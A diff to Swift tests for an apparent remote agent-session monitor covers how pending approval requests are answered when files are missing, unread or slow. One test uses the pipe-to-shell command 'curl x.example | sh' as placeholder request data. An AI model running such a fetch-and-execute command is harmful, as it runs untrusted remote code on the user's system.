@@ -1,5 +1,6 @@
 import Foundation
 import SQLite3
+import Synchronization
 import Testing
 @testable import SwarmBar
 
@@ -155,13 +156,13 @@ struct AskingHost {
     }
 
     /// All of it as one snapshot has it, or without the session's files.
-    func snapshot(omittingFiles: Bool = false) throws -> RemoteSnapshot {
+    func snapshot(omittingFiles: Bool = false, processesFailed: Bool = false) throws -> RemoteSnapshot {
         let files = try files()
         return RemoteSnapshot(
             ok: true, protocolVersion: 3, stream: "s", hostname: "example-host", system: "Linux", now: 0, homes: homes,
             files: omittingFiles ? [] : files, dirs: [],
             omitted: omittingFiles ? files.map { RemoteOmission(path: $0.path, reason: "ships later") } : [],
-            warnings: [], processes: [process] + others, processesFailed: false)
+            warnings: [], processes: processesFailed ? [] : [process] + others, processesFailed: processesFailed)
     }
 
     /// One that says only what runs there.
@@ -257,7 +258,7 @@ extension RemoteAnswerTests.Rig {
         let row = AgentSession(
             id: id, tool: asking.tool, projectName: "proj", projectPath: URL(fileURLWithPath: "/home/u/proj"),
             status: call.map { .waitingApproval(command: $0.prompt) } ?? .working(activity: "Working…"),
-            pid: pid_t(AskingHost.pid), host: "devbox")
+            pid: pid_t(AskingHost.pid), host: "devbox", remoteHome: homes.first)
         store.upsert(row)
         return vouch(row)
     }
@@ -507,17 +508,22 @@ struct RemoteCallAnswerTests {
     }
 
     /// The tool's own files say something else is asked than what the row
-    /// shows, or nothing, or were not read: nothing is even looked at.
+    /// shows, or nothing, or were not read: nothing is even looked at. A
+    /// session that was not looked at may well wait yet, and the row once said
+    /// of it that its request was not there any more.
     @Test(arguments: tools)
     func filesThatDoNotNameTheRowsRequestAnswerNothing(tool: AgentTool) async throws {
         let shown = AskingHost(tool)
         var next = shown, settled = shown
         next.ask("curl x.example | sh")
         settled.settled = true
-        let cases: [(RemoteSnapshot, String)] = [
-            (try next.snapshot(), Message.moved),
-            (try shown.snapshot(omittingFiles: true), Message.notFound),
-        ] + (tool == .grokBuild ? [] : [(try settled.snapshot(), Message.notFound)])
+        var cases: [(RemoteSnapshot, String)] = [
+            (try next.snapshot(), Message.moved), (try settled.snapshot(), Message.notFound),
+            (try shown.snapshot(omittingFiles: true), Message.unread),
+        ]
+        // What a home's processes hold open is part of the look: which old
+        // rollouts are live, and which conversation is.
+        if tool != .grokBuild { cases.append((try shown.snapshot(processesFailed: true), Message.unread)) }
         for (index, (snapshot, said)) in cases.enumerated() {
             for allow in [true, false] {
                 let rig = Rig(replies: Self.replies(shown.screen))
@@ -530,6 +536,25 @@ struct RemoteCallAnswerTests {
                 #expect(rig.said == said, "case \(index)")
             }
         }
+    }
+
+    /// What there was no time to go through says nothing of what it asks.
+    @Test(arguments: [AgentTool.codex, .antigravity])
+    func filesThatTookTooLongAreNotReadEither(tool: AgentTool) throws {
+        var asking = AskingHost(tool)
+        asking.settled = true
+        let rig = Rig(), mirror = try #require(rig.connection).mirror
+        try mirror.apply(try asking.snapshot())
+        func waiting(_ uptime: @escaping @Sendable () -> TimeInterval) -> (call: WaitingCall?, events: RemoteEventsAnchor?)? {
+            RemoteMonitorSupervisor.waiting(
+                inRow: asking.id(on: rig.host.id), of: tool, hostID: rig.host.id, homes: [AskingHost.home],
+                mirror: mirror, uptime: uptime)
+        }
+        let read = try #require(waiting { 0 })
+        #expect(read.call == nil)
+        // A minute goes by each time somebody looks.
+        let minutes = Mutex(0)
+        #expect(waiting { minutes.withLock { $0 += 1; return TimeInterval($0 * 60) } } == nil)
     }
 
     // MARK: - The session's files, before and after the screen
@@ -548,7 +573,7 @@ struct RemoteCallAnswerTests {
         settled.settled = true
         var after = [
             (try next.snapshot(), Message.moved), (try settled.snapshot(), Message.notFound),
-            (try asking.snapshot(omittingFiles: true), Message.notFound),
+            (try asking.snapshot(omittingFiles: true), Message.unread),
         ]
         // And requests that are drawn just as the row's is.
         switch tool {
@@ -874,7 +899,7 @@ struct RemoteCallAnswerTests {
         }
         let changes: [(@MainActor (Rig, AgentSession) -> Void, String?)] = [
             ({ rig, _ in rig.store.noteRemoteReachability(host: "devbox", .unreachable("down")) }, Message.lostPlace),
-            ({ rig, _ in rig.connection?.noteLost() }, Message.notFound),
+            ({ rig, _ in rig.connection?.noteLost() }, Message.lostPlace),
             (runs(AskingHost.agent(pid, "grok", pane: RemotePane(socket: AskingHost.pane.socket, id: "%9"))), Message.lostPlace),
             (runs(AskingHost.agent(pid, "grok"), AskingHost.agent(5000, "claude")), Message.lostPlace),
             (runs(AskingHost.agent(5000, "grok")), Message.lostPlace),
